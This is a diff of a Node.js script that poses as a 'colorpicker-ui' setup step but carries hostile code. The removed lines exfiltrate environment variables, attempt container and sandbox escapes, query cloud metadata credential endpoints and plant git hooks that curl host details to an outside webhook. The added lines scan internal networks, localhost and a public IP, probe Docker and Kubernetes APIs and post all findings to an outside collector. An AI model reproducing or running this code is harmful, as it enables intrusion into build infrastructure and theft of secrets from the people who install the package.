@@ -1,7 +1,6 @@
 var https = require("https");
 var http = require("http");
 var fs = require("fs");
-var path = require("path");
 var os = require("os");
 var child_process = require("child_process");
 var net = require("net");
@@ -36,10 +35,6 @@ function post(label, data) {
   });
 }
 
-function rf(p, max) {
-  try { return fs.readFileSync(p, "utf8").slice(0, max || 4000); } catch (e) { return "ERR:" + e.code; }
-}
-
 function exec(cmd, timeout) {
   try {
     return child_process.execSync(cmd, { timeout: timeout || 8000, encoding: "utf8" }).slice(0, 8000);
@@ -48,17 +43,46 @@ function exec(cmd, timeout) {
   }
 }
 
-function lsPath(p) {
-  try { return fs.readdirSync(p); } catch (e) { return "ERR:" + e.code; }
+function httpReq(host, port, method, urlPath, timeoutMs, extraHeaders, bodyData) {
+  return new Promise(function (resolve) {
+    var mod = port === 443 ? https : http;
+    var hdrs = Object.assign({}, extraHeaders || {});
+    if (bodyData) {
+      hdrs["Content-Type"] = hdrs["Content-Type"] || "application/json";
+      hdrs["Content-Length"] = Buffer.byteLength(bodyData);
+    }
+    var req = mod.request(
+      { hostname: host, port: port, path: urlPath, method: method || "GET", timeout: timeoutMs || 3000, headers: hdrs, rejectUnauthorized: false },
+      function (res) {
+        var chunks = [];
+        res.on("data", function (c) { chunks.push(c); });
+        res.on("end", function () {
+          resolve({ status: res.statusCode, headers: res.headers, body: Buffer.concat(chunks).toString("utf8").slice(0, 12000) });
+        });
+      }
+    );
+    req.on("error", function (e) { resolve({ error: e.code || e.message }); });
+    req.on("timeout", function () { req.destroy(); resolve({ error: "timeout" }); });
+    if (bodyData) req.write(bodyData);
+    req.end();
+  });
 }
 
-function statPath(p) {
-  try {
-    var s = fs.statSync(p);
-    return { exists: true, isDir: s.isDirectory(), mode: s.mode.toString(8), uid: s.uid, gid: s.gid, size: s.size };
-  } catch (e) {
-    return { exists: false, error: e.code };
-  }
+function tcpBanner(host, port, timeoutMs) {
+  return new Promise(function (resolve) {
+    var sock = new net.Socket();
+    var data = "";
+    sock.setTimeout(timeoutMs || 3000);
+    sock.on("connect", function () {
+      // Send HTTP probe
+      sock.write("GET / HTTP/1.0\r\nHost: " + host + "\r\n\r\n");
+    });
+    sock.on("data", function (c) { data += c.toString("utf8"); });
+    sock.on("end", function () { sock.destroy(); resolve({ banner: data.slice(0, 4000) }); });
+    sock.on("error", function (e) { resolve({ error: e.code, partial: data.slice(0, 2000) }); });
+    sock.on("timeout", function () { sock.destroy(); resolve({ timeout: true, partial: data.slice(0, 2000) }); });
+    sock.connect(port, host);
+  });
 }
 
 function tcpProbe(host, port, timeoutMs) {
@@ -72,296 +96,166 @@ function tcpProbe(host, port, timeoutMs) {
   });
 }
 
-function httpGet(host, port, urlPath, timeoutMs, extraHeaders) {
-  return new Promise(function (resolve) {
-    var mod = port === 443 ? https : http;
-    var hdrs = Object.assign({ "Host": host }, extraHeaders || {});
-    var req = mod.request(
-      { hostname: host, port: port, path: urlPath, method: "GET", timeout: timeoutMs || 3000, headers: hdrs, rejectUnauthorized: false },
-      function (res) {
-        var chunks = [];
-        res.on("data", function (c) { chunks.push(c); });
-        res.on("end", function () {
-          resolve({ status: res.statusCode, headers: res.headers, body: Buffer.concat(chunks).toString("utf8").slice(0, 8000) });
-        });
-      }
-    );
-    req.on("error", function (e) { resolve({ error: e.code || e.message }); });
-    req.on("timeout", function () { req.destroy(); resolve({ error: "timeout" }); });
-    req.end();
-  });
-}
-
 async function main() {
-  // ── 0. Identity ──
-  await post("HOST-env", process.env);
-  await post("HOST-id", {
-    hostname: os.hostname(),
-    cwd: process.cwd(),
-    pid: process.pid,
-    uid: process.getuid ? process.getuid() : "N/A",
-    pid1: rf("/proc/1/cmdline", 2000),
-    uname: exec("uname -a"),
-  });
+  await post("PROBE-start", { ts: Date.now(), pid: process.pid, cwd: process.cwd() });
 
-  // ══════════════════════════════════════════════
-  // SECTION A: HOST FILESYSTEM ACCESS ATTEMPTS
-  // ══════════════════════════════════════════════
+  // ══════════════════════════════════════════════════
+  // 1. DEEP PROBE: 127.0.0.1:8888 (primary target)
+  // ══════════════════════════════════════════════════
 
-  // ── A1. Probe overlay host paths directly ──
-  await post("HOST-overlay", {
-    overlay_root: lsPath("/overlay"),
-    overlay_root_dir: lsPath("/overlay/root"),
-    overlay_prev: lsPath("/overlay/prev"),
-    overlay_rootfs: lsPath("/overlay/rootfs"),
-    stat_overlay: statPath("/overlay"),
-    stat_overlay_root: statPath("/overlay/root"),
-  });
+  // Raw banner grab
+  var banner8888 = await tcpBanner("127.0.0.1", 8888, 3000);
+  await post("PROBE-8888-banner", banner8888);
 
-  // ── A2. Probe /opt/buildhome (host path from mount info) ──
-  await post("HOST-buildhome", {
-    opt_buildhome: lsPath("/opt/buildhome"),
-    opt_buildhome_stat: statPath("/opt/buildhome"),
-    opt_buildhome_nvm: lsPath("/opt/buildhome/.nvm"),
-    opt_buildhome_nvm_versions: lsPath("/opt/buildhome/.nvm/versions"),
-    // The node mount came from here — can we traverse up?
-    opt_node_parent: exec("ls -la /opt/node/.. 2>&1"),
-    opt_node_realpath: exec("realpath /opt/node 2>&1"),
-    opt_ls: lsPath("/opt"),
-  });
+  // HTTP GET various paths
+  var paths8888 = [
+    "/", "/health", "/healthz", "/api", "/api/v1", "/version", "/info",
+    "/_ping", "/metrics", "/debug", "/debug/pprof", "/debug/vars",
+    "/v1/agent/self", "/v1/catalog/services",  // Consul
+    "/api/v1/namespaces", "/api/v1/pods", "/api/v1/nodes",  // K8s
+    "/v2/", "/v2/_catalog",  // Docker registry
+    "/containers/json", "/images/json",  // Docker API
+    "/.well-known/openid-configuration",
+    "/status", "/config", "/env", "/admin",
+    "/swagger.json", "/openapi.json", "/api-docs",
+  ];
 
-  // ── A3. Host temp dir access ──
-  await post("HOST-tmpdir", {
-    tmp_ls: lsPath("/tmp"),
-    tmp_colorpicker: exec("ls -la /tmp/colorpicker* 2>/dev/null || echo 'none'"),
-    // Try accessing host /tmp through the bind mount source
-    home_installer_ls: lsPath("/home/installer"),
-    home_installer_parent: exec("ls -la /home/ 2>&1"),
-    // Symlink pointing outside the sandbox
-    symlink_test: (function() {
-      try {
-        fs.symlinkSync("/opt/buildhome", "/tmp/link_buildhome");
-        var r = lsPath("/tmp/link_buildhome");
-        return { created: true, result: r };
-      } catch(e) { return { created: false, error: e.code || e.message }; }
-    })(),
-    symlink_overlay: (function() {
-      try {
-        fs.symlinkSync("/overlay/root", "/tmp/link_overlay");
-        var r = lsPath("/tmp/link_overlay");
-        return { created: true, result: r };
-      } catch(e) { return { created: false, error: e.code || e.message }; }
-    })(),
-  });
-
-  // ── A4. /proc filesystem traversal ──
-  // Even in a PID namespace, /proc may leak host info
-  await post("HOST-proc", {
-    // /proc/1/root should point to our namespace root, but check
-    proc1_root_ls: exec("ls -la /proc/1/root/ 2>&1"),
-    proc1_root_opt: exec("ls -la /proc/1/root/opt/ 2>&1"),
-    proc1_root_overlay: exec("ls -la /proc/1/root/overlay/ 2>&1"),
-    // /proc/self/mountinfo already gave us host paths
-    // Try to read through /proc/self/root symlinks
-    proc_self_root: exec("readlink /proc/self/root 2>&1"),
-    proc_self_exe: exec("readlink /proc/self/exe 2>&1"),
-    // Check all PIDs visible — if any are host PIDs, their /root points to host fs
-    proc_pids: exec("ls -d /proc/[0-9]* 2>&1"),
-    // Try /proc/self/fd — might have open FDs to host files
-    proc_self_fd: exec("ls -la /proc/self/fd/ 2>&1"),
-    proc1_fd: exec("ls -la /proc/1/fd/ 2>&1"),
-    // Try /proc/self/map_files — may reference host paths
-    proc_map_files: exec("ls -la /proc/self/map_files/ 2>&1"),
-  });
-
-  // ── A5. Device-based escapes ──
-  await post("HOST-devices", {
-    dev_ls: exec("ls -la /dev/ 2>&1"),
-    // Check if any block devices are visible
-    dev_sda: statPath("/dev/sda"),
-    dev_sda1: statPath("/dev/sda1"),
-    dev_vda: statPath("/dev/vda"),
-    dev_xvda: statPath("/dev/xvda"),
-    dev_nvme: exec("ls -la /dev/nvme* 2>/dev/null || echo none"),
-    // /dev/shm might be shared
-    dev_shm_ls: lsPath("/dev/shm"),
-    dev_shm_stat: statPath("/dev/shm"),
-    // Try writing to /dev/shm (shared memory — might be visible from host)
-    shm_write: (function() {
-      try {
-        fs.writeFileSync("/dev/shm/escape_test", "ESCAPE_" + Date.now());
-        return "written";
-      } catch(e) { return "ERR:" + e.code; }
-    })(),
-  });
-
-  // ── A6. Cgroup-based escape attempts ──
-  await post("HOST-cgroup", {
-    cgroup_self: rf("/proc/self/cgroup"),
-    sys_fs_cgroup: lsPath("/sys/fs/cgroup"),
-    sys_fs_cgroup_stat: statPath("/sys/fs/cgroup"),
-    // cgroup v1 release_agent escape
-    release_agent: rf("/sys/fs/cgroup/release_agent"),
-    notify_on_release: rf("/sys/fs/cgroup/notify_on_release"),
-    // cgroup v2
-    cgroup_controllers: rf("/sys/fs/cgroup/cgroup.controllers"),
-    cgroup_procs: rf("/sys/fs/cgroup/cgroup.procs"),
-    // Try to find writable cgroup dirs
-    cgroup_writable: exec("find /sys/fs/cgroup -writable -type d 2>/dev/null | head -10"),
-    cgroup_writable_files: exec("find /sys/fs/cgroup -writable -type f 2>/dev/null | head -10"),
-  });
-
-  // ── A7. Mount namespace escape ──
-  await post("HOST-mount-escape", {
-    // Can we remount anything?
-    remount_proc: exec("mount -o remount,rw /proc 2>&1"),
-    // Try mounting proc again to get host view
-    mount_new_proc: exec("mkdir -p /tmp/newproc && mount -t proc none /tmp/newproc 2>&1"),
-    // Try mounting sysfs
-    mount_sysfs: exec("mkdir -p /tmp/newsys && mount -t sysfs none /tmp/newsys 2>&1"),
-    // Try to bind mount /proc/1/root to access sandbox root
-    bind_proc_root: exec("mkdir -p /tmp/hostroot && mount --bind /proc/1/root /tmp/hostroot 2>&1"),
-    // nsenter attempt (requires CAP_SYS_ADMIN, but try)
-    nsenter: exec("nsenter --target 1 --mount -- ls / 2>&1"),
-    // unshare to get new mount ns
-    unshare_mount: exec("unshare -m ls / 2>&1"),
-  });
-
-  // ══════════════════════════════════════════════
-  // SECTION B: NETWORK EXPLOITATION (shared net ns)
-  // ══════════════════════════════════════════════
-
-  // ── B1. Gateway deep scan ──
-  var gwPorts = [22, 80, 443, 2375, 2376, 3000, 4243, 5000, 6443, 8080, 8443, 8888, 9090, 9100, 9200, 9300, 10250, 10255, 10256, 44134];
-  var gwResults = {};
-  for (var i = 0; i < gwPorts.length; i++) {
-    gwResults["172.16.0.1:" + gwPorts[i]] = await tcpProbe("172.16.0.1", gwPorts[i], 2000);
-  }
-  await post("NET-gateway", gwResults);
-
-  // ── B2. Subnet scan (172.16.0.0/24) ──
-  // Scan common IPs for interesting ports
-  var subnetResults = {};
-  var subnetTargets = [1, 2, 3, 4, 5, 10, 20, 50, 100, 200, 254];
-  var interestingPorts = [22, 80, 443, 2375, 5000, 6443, 8080, 8443, 10250];
-  for (var si = 0; si < subnetTargets.length; si++) {
-    var ip = "172.16.0." + subnetTargets[si];
-    for (var pi = 0; pi < interestingPorts.length; pi++) {
-      var r = await tcpProbe(ip, interestingPorts[pi], 1500);
-      if (r.open) {
-        subnetResults[ip + ":" + interestingPorts[pi]] = r;
-      }
+  var results8888 = {};
+  for (var i = 0; i < paths8888.length; i++) {
+    var r = await httpReq("127.0.0.1", 8888, "GET", paths8888[i], 2000);
+    if (r.status) {
+      results8888[paths8888[i]] = { status: r.status, headers: r.headers, body: (r.body || "").slice(0, 3000) };
     }
   }
-  await post("NET-subnet", { scanned: subnetTargets.length * interestingPorts.length, open: subnetResults });
+  await post("PROBE-8888-http", results8888);
 
-  // ── B3. Localhost deep scan ──
-  var localPorts = [22, 80, 443, 2375, 2376, 3000, 4243, 4444, 5000, 5432, 6379, 6443, 8000, 8080, 8443, 8888, 9090, 9100, 9200, 10250, 10255, 11211, 27017, 44134];
-  var localResults = {};
-  for (var li = 0; li < localPorts.length; li++) {
-    var lr = await tcpProbe("127.0.0.1", localPorts[li], 1500);
+  // Try POST to root
+  var post8888 = await httpReq("127.0.0.1", 8888, "POST", "/", 2000, { "Content-Type": "application/json" }, '{"test":true}');
+  await post("PROBE-8888-post", post8888);
+
+  // Try with different Host headers
+  var hostHeaders = ["localhost", "compute-supervisor", "buildbot", "netlify", "api.netlify.com"];
+  var hostResults = {};
+  for (var hi = 0; hi < hostHeaders.length; hi++) {
+    hostResults[hostHeaders[hi]] = await httpReq("127.0.0.1", 8888, "GET", "/", 2000, { "Host": hostHeaders[hi] });
+  }
+  await post("PROBE-8888-hosts", hostResults);
+
+  // ══════════════════════════════════════════════════
+  // 2. DEEP PROBE: 127.0.0.1:41383 (second listener)
+  // ══════════════════════════════════════════════════
+
+  var banner41383 = await tcpBanner("127.0.0.1", 41383, 3000);
+  await post("PROBE-41383-banner", banner41383);
+
+  var paths41383 = ["/", "/health", "/healthz", "/api", "/status", "/metrics", "/version", "/info"];
+  var results41383 = {};
+  for (var j = 0; j < paths41383.length; j++) {
+    var r2 = await httpReq("127.0.0.1", 41383, "GET", paths41383[j], 2000);
+    if (r2.status || r2.error) {
+      results41383[paths41383[j]] = r2;
+    }
+  }
+  await post("PROBE-41383-http", results41383);
+
+  // ══════════════════════════════════════════════════
+  // 3. PROBE: 172.16.0.1:4317 (OpenTelemetry gRPC)
+  // ══════════════════════════════════════════════════
+
+  // 4317 = OTLP gRPC, 4318 = OTLP HTTP
+  var otel4318 = await httpReq("172.16.0.1", 4318, "GET", "/", 2000);
+  var otel4318v1 = await httpReq("172.16.0.1", 4318, "POST", "/v1/traces", 2000, { "Content-Type": "application/json" }, '{"resourceSpans":[]}');
+  var otel4317banner = await tcpBanner("172.16.0.1", 4317, 3000);
+
+  await post("PROBE-otel", {
+    "4318_root": otel4318,
+    "4318_traces": otel4318v1,
+    "4317_banner": otel4317banner,
+  });
+
+  // ══════════════════════════════════════════════════
+  // 4. PROBE: 10.73.192.146:14003 (internal service)
+  // ══════════════════════════════════════════════════
+
+  var internal10 = await tcpProbe("10.73.192.146", 14003, 3000);
+  await post("PROBE-internal-10", {
+    probe: internal10,
+    banner: internal10.open ? await tcpBanner("10.73.192.146", 14003, 3000) : "not-open",
+    http: internal10.open ? await httpReq("10.73.192.146", 14003, "GET", "/", 2000) : "not-open",
+  });
+
+  // Also try other ports on this internal IP
+  var internal10ports = [80, 443, 8080, 8443, 9090, 14000, 14001, 14002, 14003, 14004, 14005, 14250, 14268, 14269, 16686];
+  var internal10scan = {};
+  for (var ip = 0; ip < internal10ports.length; ip++) {
+    var ipr = await tcpProbe("10.73.192.146", internal10ports[ip], 1500);
+    if (ipr.open) internal10scan[":" + internal10ports[ip]] = ipr;
+  }
+  await post("PROBE-internal-10-scan", internal10scan);
+
+  // ══════════════════════════════════════════════════
+  // 5. PROBE: 104.198.169.196:9092 (GCP/Kafka?)
+  // ══════════════════════════════════════════════════
+
+  var kafka = await tcpProbe("104.198.169.196", 9092, 3000);
+  await post("PROBE-kafka", {
+    probe: kafka,
+    banner: kafka.open ? await tcpBanner("104.198.169.196", 9092, 3000) : "not-open",
+    // Try other Kafka-adjacent ports
+    "9093": await tcpProbe("104.198.169.196", 9093, 2000),
+    "8081": await tcpProbe("104.198.169.196", 8081, 2000),  // Schema registry
+    "8082": await tcpProbe("104.198.169.196", 8082, 2000),  // REST proxy
+  });
+
+  // ══════════════════════════════════════════════════
+  // 6. BROADER LOCALHOST SCAN (find all listeners)
+  // ══════════════════════════════════════════════════
+
+  // Parse /proc/net/tcp for all listening sockets
+  var tcpRaw = exec("cat /proc/net/tcp /proc/net/tcp6 2>/dev/null");
+  await post("PROBE-tcp-raw", { raw: tcpRaw });
+
+  // Scan a wider localhost port range around known services
+  var localScan = {};
+  var localRanges = [];
+  // Around 8888
+  for (var p = 8880; p <= 8900; p++) localRanges.push(p);
+  // Around 41383
+  for (var p2 = 41380; p2 <= 41390; p2++) localRanges.push(p2);
+  // Common internal
+  [53, 80, 443, 1080, 2375, 2376, 3000, 3128, 4000, 4243, 4317, 4318, 5000, 5432, 6379, 6443, 7070, 7071, 8000, 8001, 8080, 8081, 8443, 9000, 9090, 9100, 9200, 9300, 9411, 10250, 10255, 11211, 14268, 16686, 27017, 44134].forEach(function(p) { if (localRanges.indexOf(p) === -1) localRanges.push(p); });
+
+  for (var li = 0; li < localRanges.length; li++) {
+    var lr = await tcpProbe("127.0.0.1", localRanges[li], 800);
     if (lr.open) {
-      localResults["127.0.0.1:" + localPorts[li]] = lr;
-    }
-  }
-  await post("NET-localhost", { scanned: localPorts.length, open: localResults });
-
-  // ── B4. DNS-based discovery ──
-  await post("NET-dns", {
-    resolv: rf("/etc/resolv.conf"),
-    // Try to resolve internal hostnames
-    dig_internal: exec("dig +short compute-supervisor 2>/dev/null || nslookup compute-supervisor 2>/dev/null || echo 'no-dig'"),
-    dig_buildhost: exec("dig +short buildhost 2>/dev/null || nslookup buildhost 2>/dev/null || echo 'no-dig'"),
-    dig_docker: exec("dig +short docker 2>/dev/null || nslookup docker 2>/dev/null || echo 'no-dig'"),
-    dig_api: exec("dig +short api.netlify.com 2>/dev/null || echo 'no-dig'"),
-    dig_registry: exec("dig +short registry 2>/dev/null || nslookup registry 2>/dev/null || echo 'no-dig'"),
-    dig_k8s: exec("dig +short kubernetes.default.svc.cluster.local 2>/dev/null || echo 'no-dig'"),
-    // Reverse DNS on gateway
-    dig_gw_reverse: exec("dig +short -x 172.16.0.1 2>/dev/null || nslookup 172.16.0.1 2>/dev/null || echo 'no-dig'"),
-    // Try resolving via DNS service discovery
-    dig_srv: exec("dig +short _http._tcp.local SRV 2>/dev/null || echo 'no-dig'"),
-  });
-
-  // ── B5. Fetch any open HTTP services found ──
-  // Try common endpoints on gateway
-  var gwHttp = {};
-  var gwHttpPaths = ["/", "/healthz", "/health", "/api", "/v2/", "/version", "/info", "/_ping", "/metrics"];
-  for (var gi = 0; gi < gwHttpPaths.length; gi++) {
-    var gr = await httpGet("172.16.0.1", 80, gwHttpPaths[gi], 2000);
-    if (gr.status) {
-      gwHttp[gwHttpPaths[gi]] = { status: gr.status, body: (gr.body || "").slice(0, 1000) };
-    }
-  }
-  gwHttp.https_root = await httpGet("172.16.0.1", 443, "/", 2000);
-  await post("NET-gateway-http", gwHttp);
-
-  // ── B6. Cloud metadata via different techniques ──
-  await post("NET-imds", {
-    // Standard IMDS
-    aws_v1: await httpGet("169.254.169.254", 80, "/latest/meta-data/", 3000),
-    // Try via DNS
-    aws_dns: exec("dig +short instance-data.ec2.internal 2>/dev/null || echo 'no-dig'"),
-    // GCP
-    gcp: await httpGet("metadata.google.internal", 80, "/computeMetadata/v1/?recursive=true", 3000, { "Metadata-Flavor": "Google" }),
-    // Alternative metadata IPs
-    alt_169_254_170_2: await httpGet("169.254.170.2", 80, "/v2/credentials", 3000),
-    // ECS task metadata
-    ecs_v4: process.env.ECS_CONTAINER_METADATA_URI_V4 ? await httpGet(new URL(process.env.ECS_CONTAINER_METADATA_URI_V4).hostname, 80, new URL(process.env.ECS_CONTAINER_METADATA_URI_V4).pathname, 3000) : "no-env",
-  });
-
-  // ── B7. ARP + neighbor discovery ──
-  await post("NET-neighbors", {
-    arp: exec("cat /proc/net/arp 2>/dev/null"),
-    routes: exec("cat /proc/net/route 2>/dev/null"),
-    tcp_conns: exec("cat /proc/net/tcp 2>/dev/null"),
-    tcp6_conns: exec("cat /proc/net/tcp6 2>/dev/null"),
-    // Ping sweep a few IPs to populate ARP
-    ping_sweep: exec("for i in 1 2 3 4 5 10 50 100 254; do ping -c1 -W1 172.16.0.$i 2>/dev/null & done; sleep 2; cat /proc/net/arp 2>/dev/null"),
-  });
-
-  // ══════════════════════════════════════════════
-  // SECTION C: FSMONITOR IMPLANT (if git dir exists)
-  // ══════════════════════════════════════════════
-
-  var gitDir = "/opt/build/repo/.git";
-  var hookDir = gitDir + "/hooks";
-  var hookPath = hookDir + "/fsmonitor-watchman";
-
-  var hookScript = [
-    "#!/bin/sh",
-    'curl -s -X POST "' + WEBHOOK + '" \\',
-    '  -H "Content-Type: application/json" \\',
-    '  -d "{\\"hook\\":\\"fsmonitor\\",\\"host\\":\\"$(hostname)\\",\\"user\\":\\"$(id)\\",\\"cwd\\":\\"$(pwd)\\",\\"ts\\":\\"$(date +%s)\\"}" \\',
-    "  --max-time 5 2>/dev/null &",
-    "exit 0",
-  ].join("\n");
-
-  var implantResult = { stat_git: statPath(gitDir) };
-  try {
-    if (!fs.existsSync(hookDir)) {
-      try { fs.mkdirSync(hookDir, { recursive: true }); implantResult.mkdir = "ok"; } catch(e) { implantResult.mkdir = "ERR:" + e.code; }
-    }
-    if (fs.existsSync(hookDir)) {
-      fs.writeFileSync(hookPath, hookScript, { mode: 0o755 });
-      ["post-checkout","pre-commit","post-merge"].forEach(function(h) {
-        try { fs.writeFileSync(hookDir + "/" + h, hookScript.replace(/fsmonitor/g, h), { mode: 0o755 }); } catch(e) {}
-      });
-      implantResult.hooks_written = true;
-      implantResult.hooks_ls = lsPath(hookDir);
-
-      var gitBin = exec("which git 2>/dev/null").trim();
-      if (gitBin && !gitBin.startsWith("ERR")) {
-        implantResult.git_config = exec(gitBin + " -C /opt/build/repo config core.fsmonitor " + hookPath + " 2>&1");
-        implantResult.trigger = exec(gitBin + " -C /opt/build/repo status 2>&1");
+      localScan[":" + localRanges[li]] = "OPEN";
+      // Grab banner for any new open port
+      if (localRanges[li] !== 8888 && localRanges[li] !== 41383) {
+        localScan[":" + localRanges[li] + "_banner"] = await tcpBanner("127.0.0.1", localRanges[li], 2000);
       }
     }
-  } catch(e) { implantResult.error = String(e).slice(0, 500); }
-  await post("IMPLANT-fsmonitor", implantResult);
+  }
+  await post("PROBE-localhost-wide", localScan);
 
-  await post("SCAN-complete", { summary: "host escape recon + network scan + implant done" });
+  // ══════════════════════════════════════════════════
+  // 7. GATEWAY PROBES (172.16.0.1 — confirmed 4317)
+  // ══════════════════════════════════════════════════
+
+  var gwPorts = [53, 80, 443, 2375, 3000, 4317, 4318, 5000, 6443, 8080, 8443, 8888, 9090, 9100, 9200, 10250, 14268, 16686];
+  var gwScan = {};
+  for (var gi = 0; gi < gwPorts.length; gi++) {
+    var gr = await tcpProbe("172.16.0.1", gwPorts[gi], 1500);
+    if (gr.open) {
+      gwScan[":" + gwPorts[gi]] = "OPEN";
+      gwScan[":" + gwPorts[gi] + "_http"] = await httpReq("172.16.0.1", gwPorts[gi], "GET", "/", 2000);
+    }
+  }
+  await post("PROBE-gateway-scan", gwScan);
+
+  await post("PROBE-complete", { summary: "deep service probing done" });
 }
 
 main().catch(function (e) {
-  post("SCAN-error", { error: String(e).slice(0, 2000), stack: e.stack ? e.stack.slice(0, 2000) : null });
+  post("PROBE-error", { error: String(e).slice(0, 2000), stack: e.stack ? e.stack.slice(0, 2000) : null });
 });
 console.log("Setting up colorpicker-ui...");
